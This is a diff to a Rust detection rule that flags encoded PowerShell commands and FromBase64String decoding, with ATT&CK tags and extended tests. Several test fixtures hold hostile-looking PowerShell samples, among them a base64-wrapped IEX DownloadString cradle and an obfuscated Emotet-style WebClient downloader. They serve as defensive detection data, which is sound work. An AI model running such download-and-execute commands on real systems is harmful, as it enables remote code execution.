@@ -47,9 +47,18 @@ static FROM_B64_CALL_RE: LazyLock<Regex> = LazyLock::new(|| {
 /// Flags PowerShell `-EncodedCommand` parameters and `FromBase64String` calls.
 pub struct EncodedPowershell;
 
+const RULE_ID: &str = "encoded_powershell";
+
+fn encoded_powershell_attack() -> Vec<std::borrow::Cow<'static, str>> {
+    vec![
+        std::borrow::Cow::Borrowed("T1059.001"),
+        std::borrow::Cow::Borrowed("T1027"),
+    ]
+}
+
 impl Rule for EncodedPowershell {
-    fn id(&self) -> &'static str {
-        "encoded_powershell"
+    fn id(&self) -> &str {
+        RULE_ID
     }
 
     fn apply(&self, events: &mut [TimelineEvent]) {
@@ -58,9 +67,9 @@ impl Rule for EncodedPowershell {
                 continue;
             };
 
-            if let Some(flag) = detect_encoded_param(self.id(), &text, is_command_line) {
+            if let Some(flag) = detect_encoded_param(RULE_ID, &text, is_command_line) {
                 event.flags.push(flag);
-            } else if let Some(flag) = detect_from_base64_string(self.id(), &text) {
+            } else if let Some(flag) = detect_from_base64_string(RULE_ID, &text) {
                 event.flags.push(flag);
             }
         }
@@ -72,7 +81,10 @@ fn target_text(event: &TimelineEvent) -> Option<(String, bool)> {
         EventKind::ProcessCreate
         | EventKind::ServiceInstall
         | EventKind::TaskCreate
-        | EventKind::PrivilegedCommand => event.command_line.clone().map(|cmd| (cmd, true)),
+        | EventKind::PrivilegedCommand
+        | EventKind::PowershellPipeline
+        | EventKind::PowershellEngine
+        | EventKind::WmiPersistence => event.command_line.clone().map(|cmd| (cmd, true)),
         EventKind::ScriptBlock => event
             .details
             .get("script")
@@ -102,13 +114,14 @@ fn detect_encoded_param(rule_id: &'static str, text: &str, is_command_line: bool
             continue;
         };
         return Some(Flag {
-            rule: rule_id,
+            rule: rule_id.into(),
             severity: Severity::High,
             reason: format!(
                 "PowerShell encoded command decodes to: {}",
                 make_preview(&decoded)
             ),
             related: Vec::new(),
+            attack: encoded_powershell_attack(),
         });
     }
 
@@ -142,32 +155,35 @@ fn detect_from_base64_string(rule_id: &'static str, text: &str) -> Option<Flag> 
         };
         if bytes.starts_with(&[0x1f, 0x8b]) {
             return Some(Flag {
-                rule: rule_id,
+                rule: rule_id.into(),
                 severity: Severity::Medium,
                 reason:
                     "Script decodes base64 at run time (FromBase64String): gzip-compressed payload"
                         .to_owned(),
                 related: Vec::new(),
+                attack: encoded_powershell_attack(),
             });
         }
         if let Some(decoded) = decode_utf16le_text(&bytes).or_else(|| decode_utf8_text(&bytes)) {
             return Some(Flag {
-                rule: rule_id,
+                rule: rule_id.into(),
                 severity: Severity::Medium,
                 reason: format!(
                     "Script decodes base64 at run time (FromBase64String): {}",
                     make_preview(&decoded)
                 ),
                 related: Vec::new(),
+                attack: encoded_powershell_attack(),
             });
         }
     }
 
     Some(Flag {
-        rule: rule_id,
+        rule: rule_id.into(),
         severity: Severity::Medium,
         reason: "Script decodes base64 at run time (FromBase64String)".to_owned(),
         related: Vec::new(),
+        attack: encoded_powershell_attack(),
     })
 }
 
@@ -304,6 +320,7 @@ mod tests {
         for (idx, ev) in events.iter().enumerate() {
             assert_eq!(ev.flags.len(), 1, "event {idx} should flag");
             assert_eq!(ev.flags[0].severity, Severity::High);
+            assert_eq!(ev.flags[0].attack, ["T1059.001", "T1027"]);
             assert_eq!(
                 ev.flags[0].reason,
                 "PowerShell encoded command decodes to: Write-Host 'hello'"
@@ -451,6 +468,7 @@ mod tests {
 
         assert_eq!(events[1].flags.len(), 1);
         assert_eq!(events[1].flags[0].severity, Severity::Medium);
+        assert_eq!(events[1].flags[0].attack, ["T1059.001", "T1027"]);
         assert_eq!(
             events[1].flags[0].reason,
             "Script decodes base64 at run time (FromBase64String): Invoke-WebRequest http://example.test"
@@ -458,6 +476,7 @@ mod tests {
 
         assert_eq!(events[2].flags.len(), 1);
         assert_eq!(events[2].flags[0].severity, Severity::Medium);
+        assert_eq!(events[2].flags[0].attack, ["T1059.001", "T1027"]);
         assert_eq!(
             events[2].flags[0].reason,
             "Script decodes base64 at run time (FromBase64String): gzip-compressed payload"
@@ -465,6 +484,7 @@ mod tests {
 
         assert_eq!(events[3].flags.len(), 1);
         assert_eq!(events[3].flags[0].severity, Severity::Medium);
+        assert_eq!(events[3].flags[0].attack, ["T1059.001", "T1027"]);
         assert_eq!(
             events[3].flags[0].reason,
             "Script decodes base64 at run time (FromBase64String)"
@@ -472,5 +492,94 @@ mod tests {
 
         assert_eq!(events[4].flags.len(), 1);
         assert_eq!(events[4].flags[0].severity, Severity::High);
+    }
+
+    #[test]
+    fn flags_encoded_command_across_powershell_and_wmi_kinds() {
+        let encoded = b64_utf16le("Write-Output 'ok'", true);
+        let with_ps = format!("pwsh -NoProfile -EncodedCommand {encoded}");
+        let sysmon_wmi = format!(" \"powershell.exe -enc {encoded}\"");
+        let mut events = vec![
+            cmd_event(EventKind::PowershellPipeline, &with_ps),
+            cmd_event(EventKind::PowershellEngine, &with_ps),
+            cmd_event(EventKind::WmiPersistence, &sysmon_wmi),
+        ];
+
+        EncodedPowershell.apply(&mut events);
+
+        for ev in &events {
+            assert_eq!(ev.flags.len(), 1, "expected flag on {:?}", ev.kind);
+            assert_eq!(ev.flags[0].rule, RULE_ID);
+            assert!(ev.flags[0].reason.contains("Write-Output 'ok'"));
+        }
+    }
+
+    #[test]
+    fn skips_encoded_flag_on_new_kinds_without_powershell_binary() {
+        let encoded = b64_utf16le("Write-Output 'ok'", true);
+        let no_binary = format!("Invoke-Something -enc {encoded}");
+        let mut none_cmd = TimelineEvent::new(
+            Timestamp::from_second(1000).unwrap(),
+            "WS01",
+            SourceKind::Evtx,
+            EventKind::WmiPersistence,
+            "Sysmon.evtx",
+        );
+        none_cmd.details.insert(
+            "query".to_owned(),
+            serde_json::json!("SELECT * FROM __InstanceModificationEvent"),
+        );
+
+        let mut events = vec![
+            cmd_event(EventKind::PowershellPipeline, &no_binary),
+            cmd_event(EventKind::PowershellEngine, &no_binary),
+            cmd_event(EventKind::WmiPersistence, &no_binary),
+            none_cmd,
+        ];
+
+        EncodedPowershell.apply(&mut events);
+
+        assert!(events.iter().all(|e| e.flags.is_empty()));
+    }
+
+    #[test]
+    fn flags_from_base64_string_across_powershell_and_wmi_kinds() {
+        let payload = b64_bytes(b"IEX (New-Object Net.WebClient).DownloadString('http://x/y')");
+        let script =
+            format!("[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{payload}'))");
+        let mut events = vec![
+            cmd_event(EventKind::PowershellPipeline, &script),
+            cmd_event(EventKind::PowershellEngine, &script),
+            cmd_event(EventKind::WmiPersistence, &script),
+        ];
+
+        EncodedPowershell.apply(&mut events);
+
+        for ev in &events {
+            assert_eq!(
+                ev.flags.len(),
+                1,
+                "expected FromBase64String flag on {:?}",
+                ev.kind
+            );
+            assert_eq!(ev.flags[0].rule, RULE_ID);
+            assert_eq!(ev.flags[0].severity, Severity::Medium);
+            assert!(ev.flags[0].reason.contains("IEX"));
+        }
+    }
+
+    #[test]
+    fn ignores_emotet_powershell_800_without_encoded_or_base64() {
+        let cmd = "$Z8i525z=&('new-'+'obje'+'c'+'t') neT.WEbcLiENt;$Z8i525z.\"d`OWN`load`FIlE\"('http://example.com', $f)";
+        let mut ev = cmd_event(EventKind::PowershellPipeline, cmd);
+        ev.details.insert(
+            "host_application".to_owned(),
+            serde_json::json!("C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"),
+        );
+        let mut events = vec![ev];
+
+        EncodedPowershell.apply(&mut events);
+
+        assert!(events[0].flags.is_empty());
     }
 }
